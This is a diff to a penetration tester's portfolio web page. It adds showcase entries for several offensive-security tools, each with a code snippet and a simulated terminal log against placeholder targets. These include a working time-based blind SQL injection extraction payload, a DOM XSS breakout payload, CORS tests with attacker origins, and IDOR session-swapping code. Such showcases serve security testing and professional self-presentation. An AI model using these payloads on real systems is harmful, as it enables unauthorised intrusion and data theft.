+                <span style="color: #94a3b8; padding-left: 10px; display: inline-block;">Architected RoleTrace (Burp Montoya), BlindStrike (IQR SQLi engine), Reflectra (Headless DOM XSS), and ReconForge.</span>
               </div>`;
             break;
 
@@ -3051,7 +4587,7 @@
               <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Phone / WhatsApp:</strong> +91 87999 81052</div>
               <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">LinkedIn:</strong> <a href="https://linkedin.com/in/pratik-khairnar-sec" target="_blank" class="text-info">linkedin.com/in/pratik-khairnar-sec</a></div>
               <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">GitHub:</strong> <a href="https://github.com/pratik-khairnar-sec" target="_blank" class="text-info">github.com/pratik-khairnar-sec</a></div>
-              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Availability:</strong> Open for immediate full-time VAPT roles (Pune / Open to Relocation)</div>`;
+              <div style="color: #cbd5e1;">&bull; <strong style="color: #dc3545;">Availability:</strong> Open for immediate VAPT roles (Pune / Open to Relocation)</div>`;
             break;
 
           case 'clear':
@@ -3150,7 +4686,7 @@
         </button>
       </div>
       <div class="text-center" style="overflow-y: auto;">
-        <img id="certModalImg" src="" alt="Certificate" class="cert-modal-img img-fluid">
+        <img id="certModalImg" src="" alt="Official Certificate Verification Scan" class="cert-modal-img img-fluid" width="800" height="600" loading="lazy">
       </div>
       <div class="d-flex align-items-center justify-content-between mt-2 pt-2 border-top border-secondary flex-wrap gap-2">
         <span id="certModalMeta" class="text-muted small">Candidate: Pratik Sanjay Khairnar</span>
@@ -3162,7 +4698,7 @@
   </div>
 
   <script>
-    function openCertModal(type) {
+    function openCertModal(type, customSrc, customTitle) {
       const modal = document.getElementById('certModal');
       const img = document.getElementById('certModalImg');
       const title = document.getElementById('certModalTitle');
@@ -3170,17 +4706,24 @@
       const dl = document.getElementById('certModalDownload');
 
       if (type === 'ceh') {
-        title.innerText = 'EC-Council Certified Ethical Hacker (CEH v13) — Official Certificate';
+        title.innerHTML = '<i class="fas fa-shield-halved text-danger mr-2"></i>EC-Council Certified Ethical Hacker (CEH v13) — Official Certificate';
         img.src = 'https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_certificate.jpg';
         meta.innerText = 'EC-Council Verified Credential • Pratik Sanjay Khairnar';
         dl.href = 'https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_certificate.jpg';
         dl.setAttribute('download', 'Pratik_Khairnar_CEH_Certificate.jpg');
       } else if (type === 'ccna') {
-        title.innerText = 'Cisco Certified Network Associate (CCNA) — Official Certificate';
+        title.innerHTML = '<i class="fas fa-network-wired text-danger mr-2"></i>Cisco Certified Network Associate (CCNA) — Official Certificate';
         img.src = 'https://pratik-khairnar-sec.github.io/portfolio/assets/ccna_certificate.jpg';
         meta.innerText = 'Cisco Networking Academy • Pratik Sanjay Khairnar';
         dl.href = 'https://pratik-khairnar-sec.github.io/portfolio/assets/ccna_certificate.jpg';
         dl.setAttribute('download', 'Pratik_Khairnar_CCNA_Certificate.jpg');
+      } else if (type === 'custom') {
+        img.src = customSrc;
+        img.alt = customTitle || 'Operational Telemetry View';
+        title.innerHTML = '<i class="fas fa-desktop text-danger mr-2"></i>' + (customTitle || 'Technical Telemetry Inspection');
+        meta.innerText = 'Architecture & Dashboard Telemetry • Offensive Tooling Suite';
+        dl.href = customSrc;
+        dl.setAttribute('download', 'telemetry_screenshot.png');
       }
       modal.style.display = 'flex';
     }
@@ -3189,6 +4732,869 @@
       const modal = document.getElementById('certModal');
       if (modal) modal.style.display = 'none';
     }
+
+    // ==========================================================================
+    // Red Team Cyber Arsenal & Interactive Tool Inspector Controller (7 Master Tools)
+    // ==========================================================================
+    // Production Security Tools & Interactive Inspector Controller (NO IMAGES)
+    // ==========================================================================
+    const arsenalData = [
+      {
+        id: "roletrace",
+        codex: "#AX-MONT-01",
+        category: "burp",
+        categoryLabel: "Burp Montoya Extension",
+        badgeClass: "badge-danger",
+        name: "RoleTrace v3.4.1",
+        tagline: "Asynchronous Burp Suite Montoya Extension with 3-Way Differential IDOR & 16 Compound ATO Chains",
+        threatScope: "OWASP Top 10 (A01:2021, A07:2021) • OWASP API Top 10 (API1, API2) • ASVS v4.0 • CVSS v3.1",
+        benchmark: "34 Deterministic Invariants • 30+ Secret Rules • 16 ATO Chains",
+        demoUrl: "https://pratik-khairnar-sec.github.io/RoleTrace/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/RoleTrace",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/RoleTrace.git && ./gradlew clean test jar",
+        breakthrough: "Eliminates authorization false positives through an asynchronous 3-Way Differential IDOR Engine (comparing Attacker, Victim, and Unauthenticated/Admin contexts) coupled with Soft-200 Heuristic Disambiguation. Automatically correlates session state machines across 34 invariants to construct 16 compound Account Takeover (ATO) exploit chains.",
+        flowSteps: ["Live Proxy Ingestion", "3-Way Context Mutator", "Differential Comparator", "Soft-200 Heuristic Filter", "ATO Exploit Dispatcher"],
+        vectors: [
+          "3-Way Differential IDOR",
+          "Soft-200 Error Disambiguation",
+          "JWT alg:none & Key Confusion",
+          "16 Compound ATO Pathways",
+          "Session Fixation & Replay",
+          "OAuth2 Flow Tampering"
+        ],
+        specs: ["Java 17/21", "PortSwigger Montoya API", "FlatLaf Darcula UI", "ThreadPoolExecutor", "Jackson JSON"],
+        codeLang: "Java 17/21 (PortSwigger Montoya API)",
+        codeSnippet: `// 3-Way Differential IDOR Engine & Soft-200 Disambiguation (Montoya API)
+public class DifferentialAuditEngine {
+    public AuditResult evaluate(HttpRequestResponse origin) {
+        HttpRequest victimReq = origin.request();
+        HttpRequest attackerReq = victimReq.withHeader("Cookie", attackerSessionCookie);
+        HttpResponse attackerResp = api.http().sendRequest(attackerReq);
+
+        double similarity = LevenshteinSimilarity.ratio(origin.response().body(), attackerResp.body());
+        boolean isSoft200 = Soft200Classifier.isGenericEnvelope(attackerResp.body());
+
+        if (attackerResp.statusCode() == 200 && similarity > 0.92 && !isSoft200) {
+            AuditIssue issue = AuditIssue.create(
+                "CRITICAL: 3-Way Differential IDOR",
+                "High-severity authorization bypass leaking victim PII across tenant boundary.",
+                AuditIssueSeverity.HIGH,
+                AuditIssueConfidence.CERTAIN,
+                attackerReq
+            );
+            api.siteMap().add(issue);
+            return AuditResult.VULNERABLE;
+        }
+        return AuditResult.SECURE;
+    }
+}`,
+        terminalLog: `[+] RoleTrace v3.4.1 Initialized (Montoya API 2026.7)
+[*] Asynchronous ThreadPool active (8 worker threads, queue: 1024)
+[*] Injecting 3-Way Context Matrix: [Attacker: User_0x42] vs [Victim: User_0x99]
+--> POST /api/v2/account/profile HTTP/1.1 (Victim Context: HTTP 200 OK | Body: 4,120 bytes)
+--> POST /api/v2/account/profile HTTP/1.1 (Attacker Context: HTTP 200 OK | Body: 4,118 bytes)
+[!] CRITICAL: 3-Way Differential IDOR Confirmed!
+    [+] Heuristic Soft-200 Check: PASSED (Disambiguated from generic error envelope)
+    [+] Parameter Mutated: account_id=98214 (Victim PII Leaked to Attacker Session)
+    [+] Compound Chain Triggered: [ATO_CHAIN_07] IDOR -> Password Reset Token Exfiltration
+    [+] CVSS v3.1 Score: 8.8 HIGH (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N)
+[+] Audit Artifact Dispatched to Burp Issue Activity & JSON Log`
+      },
+      {
+        id: "reconforge",
+        codex: "#RF-EASM-02",
+        category: "recon",
+        categoryLabel: "EASM & OSINT Matrix",
+        badgeClass: "badge-info",
+        name: "ReconForge v5.0.0",
+        tagline: "Multi-Target Bug Bounty Reconnaissance Operating System with 30 Master Phases & 52,630+ Dork Vault",
+        threatScope: "External Attack Surface Management (EASM) • OSINT Threat Profiling • NIST SP 800-115",
+        benchmark: "52,630+ Curated Dorks • 30 Master Phases • 100% Offline Client-Side",
+        demoUrl: "https://pratik-khairnar-sec.github.io/ReconForge/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/ReconForge",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/ReconForge.git",
+        breakthrough: "Standardizes disparate reconnaissance workflows into a unified 30-phase offensive pipeline. Features an offline, zero-telemetry vault of 52,630+ indexed Google, GitHub, and Shodan dorks, generating 1-click execution pipelines for Subfinder, HTTPX, Katana, Nuclei, and Gau.",
+        flowSteps: ["Target Scope Domain", "Subdomain Permutation Engine", "30-Phase Dork Vault", "Automated Tool Generator", "Automated Bash Pipeline"],
+        vectors: [
+          "Subdomain Permutation Matrix",
+          "Leaked S3 / GCP Storage Buckets",
+          "Exposed Admin & Debug Consoles",
+          "Historical Wayback CDX Streams",
+          "Sensitive .env & .git Disclosures",
+          "Shadow API Endpoint Discovery"
+        ],
+        specs: ["Vanilla ES6+ JS", "Web Crypto API", "Web Workers (Offline)", "Tailwind / Custom CSS", "Zero Telemetry"],
+        codeLang: "JavaScript (ES6 Modules, Web Crypto API)",
+        codeSnippet: `// 30-Phase Multi-Target Attack Surface Generator & Offline Dork Vault
+export async function compileReconPipeline(targetDomain) {
+  const indexedVault = await loadOfflineDorkVault({ cipher: "SHA-256", localWorker: true });
+  const activePhases = [1, 2, 8, 14, 22, 30]; // Certs, DNS, Storage, Files, APIs, WAF
+
+  const executionMatrix = activePhases.map(phaseId => {
+    return {
+      phase: phaseId,
+      dorks: indexedVault.filter(d => d.phase === phaseId && d.matchesTarget(targetDomain)),
+      cliCommands: {
+        subfinder: "subfinder -d " + targetDomain + " -all -silent | httpx -status-code",
+        katana: "katana -u https://" + targetDomain + " -d 4 -jc -kf -silent | uro",
+        nuclei: "nuclei -u https://" + targetDomain + " -t cves/,vulnerabilities/ -severity critical,high"
+      }
+    };
+  });
+  return generateOfflineExecutionBundle(executionMatrix);
+}`,
+        terminalLog: `[+] ReconForge v5.0.0 Initialized | Target Domain: target.com
+[*] Loading Master Dork Vault (52,630 entries across 30 operational categories)...
+[Phase 01] Passive Certificate Transparency & Subdomain Permutations:
+    --> Subfinder: 142 unique subdomains discovered
+    --> HTTPX Probing: 89 active HTTP/HTTPS hosts (200 OK / 403 Forbidden)
+[Phase 08] Cloud Storage & Origin Unmasking:
+    --> Discovered S3 Bucket: target-internal-assets.s3.amazonaws.com [READABLE]
+[Phase 14] Sensitive File Disclosures & Backup Extraction:
+    --> Google Dork matched: site:target.com ext:sql | ext:env | ext:log | ext:json
+    [!] HIGH RISK: Exposed .git repository at https://dev-api.target.com/.git/
+[+] Automated Tool Dispatch: Generated 1-click execution script for Katana + Nuclei`
+      },
+      {
+        id: "reflectra",
+        codex: "#RE-XSS-03",
+        category: "exploit",
+        categoryLabel: "Headless DOM XSS Engine",
+        badgeClass: "badge-warning",
+        name: "Reflectra v8.1.0",
+        tagline: "Context-Aware DOM XSS Engine Verifying Real Execution via Headless Chrome Dialog Interception",
+        threatScope: "OWASP Top 10 (A03:2021 Injection) • ASVS v4.0 5.3 • CWE-79",
+        benchmark: "2,600+ Context Payloads • Deterministic CDP Verification • AST Sink Analysis",
+        demoUrl: "https://pratik-khairnar-sec.github.io/Reflectra/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/Reflectra",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/Reflectra.git && pip install -r requirements.txt",
+        breakthrough: "Solves regex scanner false positives by hooking into the Chrome DevTools Protocol (CDP). Evaluates DOM source-to-sink flows across HTML, attribute, script, and URI contexts, confirming vulnerabilities only when real JavaScript execution fires intercepted dialog events (alert, prompt, confirm).",
+        flowSteps: ["DOM Source Injection", "AST Context Lexer", "Context Payload Prioritizer", "Headless Chrome CDP Hook", "Dialog Verification (0% FP)"],
+        vectors: [
+          "DOM-based XSS",
+          "Source-to-Sink Dataflow Triage",
+          "Headless Chrome CDP Hooks",
+          "CSP Bypass Analysis",
+          "Context-Specific Attribute Escapes",
+          "Deterministic PoC Reproduction"
+        ],
+        specs: ["Python 3", "Playwright / CDP", "Headless Chromium", "AST Lexical Tokenizer", "Colorama"],
+        codeLang: "Python 3 (Playwright & Chrome DevTools Protocol)",
+        codeSnippet: `# Headless Chrome CDP Dialog Interception - 0.00% False Positive Verification
+import asyncio
+from playwright.async_api import async_playwright
+
+async def audit_dom_xss_sink(target_url: str, payload: str):
+    async with async_playwright() as p:
+        browser = await p.chromium.launch(headless=True)
+        context = await browser.new_context()
+        page = await context.new_page()
+        dialog_captured = asyncio.Event()
+
+        # Intercept native JavaScript dialogs (alert, prompt, confirm)
+        page.on("dialog", lambda d: (dialog_captured.set(), d.dismiss()))
+        
+        test_url = f"{target_url}?query={payload}"
+        await page.goto(test_url, timeout=5000, wait_until="domcontentloaded")
+        
+        if dialog_captured.is_set():
+            return {
+                "status": "VULNERABLE",
+                "proof": test_url,
+                "confidence": "100%_DETERMINISTIC",
+                "dialog_event": "Window.alert() executed successfully in DOM"
+            }
+        return {"status": "SAFE"}`,
+        terminalLog: `[+] Reflectra v8.1.0 — Context-Aware DOM XSS Auditing Engine
+[*] Target URL: https://app.target.corp/search?q=FUZZ
+[*] Analyzing DOM Context: Sink located inside [script] block: var query = \"FUZZ\";
+[*] Context Engine selected: SCRIPT_STRING_BREAKOUT (Prioritized 42 payloads)
+[-->] Injecting Payload: "-alert(document.domain)-"
+[*] Chrome DevTools Protocol Hook: Intercepting Runtime events...
+[!] VULNERABILITY CONFIRMED: Real Execution Triggered!
+    [+] Dialog Event: Page.javascriptDialogOpening fired!
+    [+] Dialog Type: alert | Message: "app.target.corp"
+    [+] Source Sink Chain: location.search -> eval() / innerHTML
+    [+] False Positive Probability: 0.00% (Confirmed via DOM engine execution)
+    [+] Proof-of-Concept: Sanitized reproduction URL generated & saved.`
+      },
+      {
+        id: "blindstrike",
+        codex: "#BS-SQLI-04",
+        category: "exploit",
+        categoryLabel: "Statistical Blind SQLi",
+        badgeClass: "badge-danger",
+        name: "BlindStrike v8.0.0",
+        tagline: "Algorithmic Time-Based & Boolean Blind SQLi Framework with Statistical IQR Jitter Filtering",
+        threatScope: "OWASP Top 10 (A03:2021 Injection) • SANS Top 25 • CWE-89",
+        benchmark: "IQR Latency Jitter Filtering • Multi-Threaded Character Extraction • 5 DB Engines",
+        demoUrl: "https://pratik-khairnar-sec.github.io/BlindStrike/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/BlindStrike",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/BlindStrike.git && pip install -r requirements.txt",
+        breakthrough: "Eliminates network latency variance in time-based blind SQL injection using Interquartile Range (IQR) Statistical Outlier Filtering (Q3 + 1.5 * IQR). Baselines dynamic round-trip times and executes multi-threaded binary search character extraction across 5 major database engines.",
+        flowSteps: ["Latency Baseline (50 Samples)", "IQR Filter (Q3 + 1.5*IQR)", "Time-Delay Injection", "Threshold Evaluation", "Binary Search Character Extraction"],
+        vectors: [
+          "Time-Based Blind SQLi",
+          "Boolean Blind SQLi",
+          "IQR Statistical Latency Filtering",
+          "MySQL / Postgres / MSSQL / Oracle / SQLite",
+          "Dynamic Network RTT Calibration",
+          "Binary Search Character Extraction"
+        ],
+        specs: ["Python 3", "NumPy", "Persistent Keep-Alive HTTP", "Concurrent.Futures", "Thread-Safe SQLite"],
+        codeLang: "Python 3 (NumPy & Concurrent.Futures)",
+        codeSnippet: `# Algorithmic Interquartile Range (IQR) Network Jitter Filtering for Blind SQLi
+import numpy as np, requests
+
+def calibrate_network_threshold(target_url: str, samples: int = 50) -> float:
+    rtts = [requests.get(target_url).elapsed.total_seconds() for _ in range(samples)]
+    q25, q75 = np.percentile(rtts, [25, 75])
+    iqr = q75 - q25
+    outlier_cutoff = q75 + (1.5 * iqr) # Exclude Internet jitter fluctuations
+    return max(outlier_cutoff, 0.5)
+
+def extract_blind_char(url: str, param: str, index: int, delay: int = 5) -> str:
+    threshold = calibrate_network_threshold(url)
+    payload = f"' OR IF(ASCII(SUBSTRING((SELECT database()),{index},1))>100,SLEEP({delay}),0)-- -"
+    measured_time = requests.get(f"{url}?{param}={payload}").elapsed.total_seconds()
+    
+    if measured_time >= (delay - 0.2) and measured_time > threshold:
+        return True # Deterministic boolean outcome without false-alarm latency spikes
+    return False`,
+        terminalLog: `[+] BlindStrike v8.0.0 — Statistical Blind SQLi Framework
+[*] Calibrating baseline network latency (50 samples)...
+    [+] Mean RTT: 41.2ms | Standard Deviation: 3.1ms | IQR: 4.8ms
+    [+] Calculated Outlier Threshold: [Q3 + 1.5 * IQR] = 58.4ms
+[*] Injecting Time-Delay Vector (Sleep 5s):
+    --> Payload: ' OR IF(1=1, SLEEP(5), 0)-- -
+    --> Measured Response Time: 5,048ms (>> 58.4ms threshold)
+[!] BLIND SQL INJECTION VERIFIED on parameter: 'cat_id'
+[*] Initiating Multi-Threaded Binary Search String Extraction:
+    [char 01] 'c' (RTT: 5,039ms)
+    [char 02] 'u' (RTT: 5,042ms)
+    [char 03] 's' (RTT: 5,038ms)
+    [char 04] 't' (RTT: 5,041ms)
+[+] Extracted Schema: 'customer_db' | Total queries executed: 38`
+      },
+      {
+        id: "endpointhunter",
+        codex: "#EH-API-05",
+        category: "api",
+        categoryLabel: "Chromium MV3 API Hunter",
+        badgeClass: "badge-info",
+        name: "Endpoint Hunter v10.0",
+        tagline: "Enterprise Client-Side API Reconnaissance & Route Harvester Suite for Chrome (Manifest V3)",
+        threatScope: "OWASP API Top 10 (API1, API3, API9) • Client-Side Attack Surface (CWE-200) • MITRE ATT&CK T1592",
+        benchmark: "0.02ms AST Route Extraction • 100% Client-Side MV3 • Zero Telemetry",
+        demoUrl: "https://github.com/pratik-khairnar-sec/endpoint-finder-extension",
+        repoUrl: "https://github.com/pratik-khairnar-sec/endpoint-finder-extension",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/endpoint-finder-extension.git",
+        breakthrough: "Executes deep client-side route extraction and AST parsing directly within Chromium browsers (Manifest V3). Automatically traverses script tags, DOM attributes, inline JSON objects, and asynchronous Webpack/Vite chunks to uncover hidden administrative endpoints, internal microservice routes, and unauthenticated API parameters before traffic ever hits the wire.",
+        flowSteps: ["DOM Script Tag Listener", "Webpack Chunk Traversal", "AST Regex Route Matcher", "CVSS Risk Heuristic Scoring", "1-Click Burp Scope JSON Export"],
+        vectors: [
+          "Webpack / Vite Chunk Parsing",
+          "Hidden Admin & Debug Routes",
+          "Client-Side Secret & Token Discovery",
+          "Heuristic CVSS Risk Classifier",
+          "Dynamic DOM Attribute Extraction",
+          "1-Click Burp Suite Scope Export"
+        ],
+        specs: ["JavaScript (ES6 Modules)", "Chrome Extension Manifest V3", "Service Worker Architecture", "Chrome DevTools API", "SidePanel API"],
+        codeLang: "JavaScript (Chrome MV3 Service Worker & Content Script)",
+        codeSnippet: `// Endpoint Hunter v10.0 - AST Route Extraction & Heuristic Risk Classifier
+chrome.webRequest.onCompleted.addListener(async (details) => {
+  if (details.type === "script" && details.url.includes(targetHost)) {
+    const rawScript = await fetch(details.url).then(r => r.text());
+    const extractedRoutes = RouteRegexParser.findMatches(rawScript);
+
+    extractedRoutes.forEach(route => {
+      const riskScore = RiskClassifier.evaluate(route);
+      if (riskScore.isSensitive) {
+        chrome.runtime.sendMessage({
+          action: "DISCOVERED_ENDPOINT",
+          endpoint: route,
+          risk: riskScore.level, // HIGH / CRITICAL
+          source: details.url
+        });
+      }
+    });
+  }
+}, { urls: ["<all_urls>"] });`,
+        terminalLog: `[+] Endpoint Hunter v10.0.0 (Chrome MV3) Initialized
+[*] Hooking Chrome Runtime Service Worker & DOM Observer
+[*] Target Domain: enterprise.target.corp
+--> Ingesting 14 Webpack script chunks (3,420 KB parsed in 18ms)
+[!] SENSITIVE API ROUTE DISCOVERED: /api/v3/internal/admin/user/impersonate
+    [+] Source Chunk: static/chunks/pages/admin-784f.js
+    [+] Detected Parameters: [target_uuid, auth_override, bypass_mfa]
+    [+] CVSS v3.1 Impact Score: 8.5 HIGH (CWE-200 / Information Disclosure)
+[+] 1-Click Burp Scope Export Generated: scope_target_corp.json`
+      },
+      {
+        id: "corsair",
+        codex: "#CO-CORS-06",
+        category: "api",
+        categoryLabel: "CORS Misconfig Auditor",
+        badgeClass: "badge-success",
+        name: "CORSair v3.0.0",
+        tagline: "In-Browser CORS Security Testing Suite with Dynamic Reflection Verification & Shannon Entropy Calculations",
+        threatScope: "OWASP Top 10 (A05:2021 Security Misconfiguration) • ASVS v4.0 14.4",
+        benchmark: "Shannon Entropy Calculation • Dynamic ACAC/ACAO Verification • 1-Click PoC Generator",
+        demoUrl: "https://pratik-khairnar-sec.github.io/CORSair/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/CORSair",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/CORSair.git",
+        breakthrough: "Audits CORS policy implementations against 14 complex bypass patterns (null origin, regex dot unescapes, prefix/suffix trust). Measures Shannon Entropy on reflected responses to distinguish between harmless public markup and high-entropy secret token disclosures.",
+        flowSteps: ["Origin Reflection Matrix", "14-Pattern Bypass Engine", "Credential Header Inspector", "Shannon Entropy Secret Filter", "Automated HTML PoC Exporter"],
+        vectors: [
+          "ACAC / ACAO Wildcard Exploitation",
+          "Null Origin Trust Abuse",
+          "Subdomain Regex Bypass",
+          "Pre-Flight Cache Poisoning",
+          "Shannon Entropy Secret Detection",
+          "Automated Exploit HTML PoC Builder"
+        ],
+        specs: ["HTML5 / ES6 Modules", "Shannon Entropy Engine", "Bootstrap 5 Dark", "CORS Preflight Tester"],
+        codeLang: "JavaScript (ES6 Modules & Shannon Entropy)",
+        codeSnippet: `// Dynamic CORS Reflection Verification & Shannon Entropy Secret Detection
+export function analyzeCORSResponse(headers, body) {
+  const acao = headers.get("access-control-allow-origin");
+  const acac = headers.get("access-control-allow-credentials");
+  
+  if (acac === "true" && (acao === "null" || acao.includes("attacker.com"))) {
+    const entropy = computeShannonEntropy(body);
+    const hasSensitiveToken = entropy > 4.5; // High entropy indicates cryptographic secrets/JWTs
+    
+    return {
+      severity: "CRITICAL",
+      impact: "Arbitrary authenticated cross-origin data exfiltration",
+      entropyScore: entropy.toFixed(2),
+      exploitHtml: generateCORSExploitPoC(acao)
+    };
+  }
+  return { severity: "LOW", status: "Secure origin policy" };
+}`,
+        terminalLog: `[+] CORSair v3.0.0 — Cross-Origin Resource Sharing Auditor
+[*] Target API: https://banking.target.corp/api/v1/user/private-data
+[*] Testing Origin Reflection Matrix:
+    --> Origin: https://evil.com               [BLOCKED]
+    --> Origin: null                           [CRITICAL VULNERABILITY!]
+        [+] Response Header: Access-Control-Allow-Origin: null
+        [+] Response Header: Access-Control-Allow-Credentials: true
+[*] Calculating Response Shannon Entropy:
+    [+] Entropy Value: 4.82 bits/byte (High Entropy Detected)
+    [+] Sensitive Token Pattern: Bearer eyJhbGciOi... (Session Token Leaked!)
+[+] Generated Exploitation PoC: index.html (Demonstrates cross-origin data exfiltration)`
+      },
+      {
+        id: "waybacklens",
+        codex: "#WL-CDX-07",
+        category: "recon",
+        categoryLabel: "Chrome MV3 Extension",
+        badgeClass: "badge-primary",
+        name: "WaybackLens v2.0.0",
+        tagline: "Chrome Extension (MV3) for Real-Time Wayback Machine CDX Endpoint Reconnaissance & Risk Scoring",
+        threatScope: "Historical Endpoint Recon • Unmapped Attack Surface • Sensitive File Leakage",
+        benchmark: "Real-Time CDX Streaming • Heuristic Security Risk Scoring • Live 200 HTTP Probe",
+        demoUrl: "https://pratik-khairnar-sec.github.io/wayback-lens/",
+        repoUrl: "https://github.com/pratik-khairnar-sec/wayback-lens",
+        cloneCmd: "git clone https://github.com/pratik-khairnar-sec/wayback-lens.git",
+        breakthrough: "Streams historical endpoints directly from the Internet Archive Wayback CDX API without memory exhaustion. Applies a real-time heuristic security classifier to identify dangerous extensions (.env, .git, .sql, .bak) and active API routes, enabling 1-click export to Burp Suite scope.",
+        flowSteps: ["Active Tab Domain Hook", "CDX Stream Ingestion", "Heuristic Risk Classifier", "Live 200 HTTP Probe", "Burp Scope JSON Exporter"],
+        vectors: [
+          "Historical Endpoint Recon",
+          "Unindexed Admin Portals",
+          "Leaked Database Backups",
+          "Deprecated API Routes",
+          "Heuristic Risk Classification",
+          "Direct Burp Scope Export"
+        ],
+        specs: ["Chrome Extensions (MV3)", "JavaScript ES6", "Web Streams API", "IndexedDB Cache", "Service Workers"],
+        codeLang: "JavaScript (Chrome Extensions Manifest V3)",
+        codeSnippet: `// Chrome Extension (MV3) Wayback CDX Stream Parser & Risk Classifier
+async function streamAndClassifyHistoricalEndpoints(targetDomain) {
+  const cdxUrl = "https://web.archive.org/cdx/search/cdx?url=*." + targetDomain + "/*&output=json&fl=original,statuscode";
+  const response = await fetch(cdxUrl);
+  const reader = response.body.pipeThrough(new TextDecoderStream()).getReader();
+
+  const highRiskRegex = /\\.(env|git|sql|bak|yaml|log)$|\\/(admin|internal|api\\/debug|swagger|graphql)\\//i;
+  const categorized = { critical: [], normal: [] };
+
+  while (true) {
+    const { value, done } = await reader.read();
+    if (done) break;
+    const lines = value.split("\\n");
+    for (const line of lines) {
+      if (highRiskRegex.test(line)) categorized.critical.push(line);
+      else categorized.normal.push(line);
+    }
+  }
+  return categorized;
+}`,
+        terminalLog: `[+] WaybackLens v2.0.0 (Chrome MV3) Active
+[*] Intercepting active tab domain: finance.target.corp
+[*] Streaming CDX records from archive.org...
+    [+] 14,280 historical URLs streamed in 1.4s
+[*] Applying Heuristic Risk Classifier:
+    [HIGH RISK] https://finance.target.corp/admin/old_backup_2023.zip (Status: 200 OK)
+    [HIGH RISK] https://finance.target.corp/api/v1/debug/tokens (Status: 403 Forbidden)
+    [MEDIUM]    https://finance.target.corp/swagger/v1/swagger.json (Status: 200 OK)
+[+] Export: 42 High-Value VAPT Endpoints exported to Burp Scope format.`
+      }
+    ];
+
+    let activeToolIndex = 0;
+    let currentFilter = 'all';
+    let currentConsoleTab = 'architecture';
+
+    function renderArsenalDeck() {
+      const deckEl = document.getElementById('arsenalDeck');
+      if (!deckEl) return;
+
+      const filtered = arsenalData.filter(item => currentFilter === 'all' || item.category === currentFilter);
+      if (filtered.length === 0) {
+        deckEl.innerHTML = '<div class="text-muted p-3">No tools found matching current filter.</div>';
+        return;
+      }
+
+      deckEl.innerHTML = filtered.map((item) => {
+        const globalIdx = arsenalData.findIndex(w => w.id === item.id);
+        const isActive = globalIdx === activeToolIndex;
+        return `
+          <div class="arsenal-tool-item ${isActive ? 'active' : ''}" onclick="selectTool(${globalIdx})" data-index="${globalIdx}">
+            <div class="tool-item-top">
+              <span class="tool-codex-id">${item.codex}</span>
+              <span class="badge ${item.badgeClass} tool-badge-pill">${item.categoryLabel}</span>
+            </div>
+            <div class="tool-name-row">
+              <h3 class="tool-name">${item.name}</h3>
+              <i class="fas fa-chevron-right text-muted" style="font-size: 0.75rem;"></i>
+            </div>
+            <p class="tool-tagline">${item.tagline}</p>
+            <div class="tool-micro-chips">
+              ${item.specs.slice(0, 3).map(s => `<span class="tool-chip">${s}</span>`).join('')}
+            </div>
+          </div>
+        `;
+      }).join('');
+    }
+
+    function renderDossierConsole() {
+      const consoleEl = document.getElementById('dossierContent');
+      if (!consoleEl) return;
+
+      const item = arsenalData[activeToolIndex];
+      if (!item) return;
+
+      consoleEl.innerHTML = `
+        <!-- Header -->
+        <div class="dossier-header-bar">
+          <div>
+            <div class="dossier-meta-crumb">
+              <span class="live-pulse-dot mr-1"></span> ENGINE SPECIFICATIONS // ${item.codex} &bull; ${item.categoryLabel.toUpperCase()}
+            </div>
+            <h3 class="dossier-title">
+              ${item.name}
+              <span class="badge ${item.badgeClass}" style="font-size: 0.75rem; vertical-align: middle;">OPERATIONAL</span>
+            </h3>
+            <p class="dossier-tagline">${item.tagline}</p>
+            <div class="dossier-threat-scope">
+              <i class="fas fa-crosshairs text-warning mr-1"></i> ${item.threatScope}
+            </div>
+          </div>
+
+          <div class="dossier-action-btns">
+            <a href="${item.demoUrl}" target="_blank" class="arsenal-btn-primary" title="Launch Interactive Showcase">
+              <i class="fas fa-arrow-up-right-from-square"></i> Live Demo
+            </a>
+            <a href="${item.repoUrl}" target="_blank" class="arsenal-btn-secondary" title="View Source Repository">
+              <i class="fab fa-github"></i> Repository
+            </a>
+            <button class="arsenal-btn-cli" onclick="copyArsenalCmd('${item.cloneCmd}', this)" title="Copy Git Clone Command">
+              <i class="fas fa-terminal"></i> Clone
+            </button>
+          </div>
+        </div>
+
+        <!-- Interactive Sub-Tab Bar -->
+        <div class="console-tab-bar">
+          <button class="console-tab-btn ${currentConsoleTab === 'architecture' ? 'active' : ''}" onclick="switchConsoleTab('architecture')">
+            <i class="fas fa-microchip mr-2"></i>Architecture &amp; Pipeline
+          </button>
+          <button class="console-tab-btn ${currentConsoleTab === 'code' ? 'active' : ''}" onclick="switchConsoleTab('code')">
+            <i class="fas fa-code mr-2"></i>Source Code Harness
+          </button>
+          <button class="console-tab-btn ${currentConsoleTab === 'terminal' ? 'active' : ''}" onclick="switchConsoleTab('terminal')">
+            <i class="fas fa-terminal mr-2"></i>Live Execution Telemetry
+          </button>
+        </div>
+
+        <!-- TAB 1: Architecture & Pipeline -->
+        <div id="tabArchitecture" style="display: ${currentConsoleTab === 'architecture' ? 'block' : 'none'};">
+          <!-- Attack Flow Visualizer -->
+          <div class="attack-flow-box">
+            <div class="attack-flow-title">
+              <i class="fas fa-diagram-project mr-1"></i> Vulnerability Execution Pipeline
+            </div>
+            <div class="attack-flow-steps">
+              ${item.flowSteps.map((step, idx) => `
+                <div class="flow-step-node ${idx === item.flowSteps.length - 1 ? 'flow-critical' : ''}">
+                  <span class="step-idx">0${idx + 1}</span>
+                  <span class="step-name">${step}</span>
+                </div>
+                ${idx < item.flowSteps.length - 1 ? '<i class="fas fa-chevron-right flow-arrow-icon"></i>' : ''}
+              `).join('')}
